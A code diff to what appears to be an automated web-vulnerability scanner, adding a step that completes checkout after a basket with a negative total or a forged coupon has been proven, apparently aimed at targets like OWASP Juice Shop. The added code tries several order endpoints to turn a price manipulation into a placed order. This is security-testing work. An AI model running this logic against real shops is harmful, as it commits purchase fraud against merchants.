@@ -53,6 +53,32 @@ def _canary(prefix: str = "zdlogic") -> str:
     return f"{prefix}{secrets.token_hex(4)}"
 
 
+
+def try_checkout(ctx, base: str, headers: dict, bid) -> str:
+    """Complete the purchase after a proven basket/coupon manipulation.
+
+    Many apps only register the flaw at order placement; a discount sitting
+    in a basket is a proof, a checked-out order is the impact. Tries the
+    conventional checkout shapes; returns a short evidence note ("" when no
+    checkout endpoint accepted). Scope-gated by construction: same origin,
+    caller's own session/basket only."""
+    bid = bid or 1
+    attempts = [
+        ("POST", f"{base}/rest/basket/{bid}/checkout", {}),
+        ("POST", f"{base}/api/Orders", {"BasketId": bid}),
+        ("POST", f"{base}/rest/order", {"BasketId": bid}),
+        ("POST", f"{base}/checkout", {"BasketId": bid}),
+    ]
+    for method, url, body in attempts:
+        r = ctx.client.request(method, url, json=body, headers=headers)
+        if r is None or not (200 <= r.status_code < 300):
+            continue
+        text = r.text or ""
+        if re.search(r"order|confirmation|checkout|success", text, re.I) \
+                and not re.search(r"error|invalid|failed", text, re.I):
+            return f"checkout completed via {method} {url}: {text[:160]}"
+    return ""
+
 # --------------------------------------------------------------------------- #
 # Z85 (ZeroMQ) encoding — the coupon codec Juice Shop and similar shops use
 # --------------------------------------------------------------------------- #
@@ -167,6 +193,10 @@ class BusinessLogic(AttackModule):
                 tags=["business-logic", "negative-total", "single-use"],
             ))
             if negative:
+                note = try_checkout(ctx, base, headers, bid)
+                if note:
+                    findings[-1].description += " " + note
+                    findings[-1].evidence.response_body += "\n" + note
                 break  # one solid proof per class
         return findings
 
@@ -202,6 +232,10 @@ class BusinessLogic(AttackModule):
                                       response_body=f"forged from plaintext: {plain}\n{body[:300]}"),
                     tags=["business-logic", "forged-coupon", "crypto", "single-use"],
                 ))
+                note = try_checkout(ctx, base, headers, bid)
+                if note:
+                    findings[-1].description += " " + note
+                    findings[-1].evidence.response_body += "\n" + note
                 return findings  # one proof is enough
         return findings
 
